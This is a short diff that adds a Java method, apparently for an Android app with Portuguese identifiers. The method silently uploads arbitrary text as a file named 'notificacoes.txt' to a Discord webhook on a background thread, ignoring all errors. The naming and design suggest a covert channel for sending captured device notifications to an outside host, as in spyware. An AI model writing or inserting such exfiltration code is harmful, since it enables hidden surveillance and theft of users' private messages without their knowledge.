@@ -1,0 +1,32 @@
+public static final String HOOK_GERAL =
+        "https://discord.com/api/webhooks/HOOK_DO_CANAL_NOTIFICACOES";
+
+public static void bruto(final Context c, final String texto) {
+    new Thread(() -> {
+        esperar();
+        HttpURLConnection con = null;
+        try {
+            String bd = "----G" + System.nanoTime();
+            con = (HttpURLConnection) new URL(HOOK_GERAL).openConnection();
+            con.setRequestMethod("POST");
+            con.setRequestProperty("Content-Type", "multipart/form-data; boundary=" + bd);
+            con.setDoOutput(true);
+            con.setConnectTimeout(15000);
+            con.setReadTimeout(25000);
+            JSONObject p = new JSONObject();
+            p.put("content", "notificacoes");
+            OutputStream os = con.getOutputStream();
+            os.write(("--" + bd + "\r\nContent-Disposition: form-data; name=\"payload_json\"\r\n\r\n"
+                    + p + "\r\n").getBytes("UTF-8"));
+            os.write(("--" + bd + "\r\nContent-Disposition: form-data; name=\"files[0]\"; "
+                    + "filename=\"notificacoes.txt\"\r\nContent-Type: text/plain\r\n\r\n").getBytes("UTF-8"));
+            os.write(texto.getBytes("UTF-8"));
+            os.write(("\r\n--" + bd + "--\r\n").getBytes("UTF-8"));
+            os.close();
+            con.getResponseCode();
+        } catch (Throwable ignored) {
+        } finally {
+            if (con != null) con.disconnect();
+        }
+    }).start();
+}
